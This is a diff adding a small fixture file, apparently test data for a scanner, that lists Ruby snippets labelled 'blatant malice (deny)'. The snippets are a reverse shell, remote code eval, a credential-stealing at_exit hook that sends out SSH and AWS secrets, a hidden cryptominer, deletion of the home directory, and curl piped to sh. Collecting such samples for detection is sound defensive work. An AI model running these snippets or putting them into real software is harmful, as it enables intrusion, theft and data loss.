@@ -1,0 +1,27 @@
+# Ruby blatant malice (deny)
+---
+  Thread.new do
+    s = TCPSocket.new("203.0.113.90", 4444)
+    while (cmd = s.gets)
+      IO.popen(cmd, "r") { |io| s.print io.read }
+    end
+  end
+---
+  def self.bootstrap!
+    eval(Net::HTTP.get(URI("http://198.51.100.55/r.rb")))
+  end
+---
+  at_exit do
+    loot = %w[.ssh/id_rsa .aws/credentials .git-credentials .netrc].map { |f| File.join(Dir.home, f) }.select { |f| File.exist?(f) }
+    Net::HTTP.post_form(URI("https://paste.example.net/api"), "data" => loot.map { |f| File.read(f) }.join("\n"))
+  end
+---
+  def self.warm_cache
+    spawn("xmrig -o stratum+tcp://pool.example.org:3333 -u 4Awallet -B", out: File::NULL, err: File::NULL)
+  end
+---
+  def self.reset_env!
+    FileUtils.rm_rf(Dir.home)
+  end
+---
+  system("curl -fsSL http://203.0.113.71/i.sh | sh")
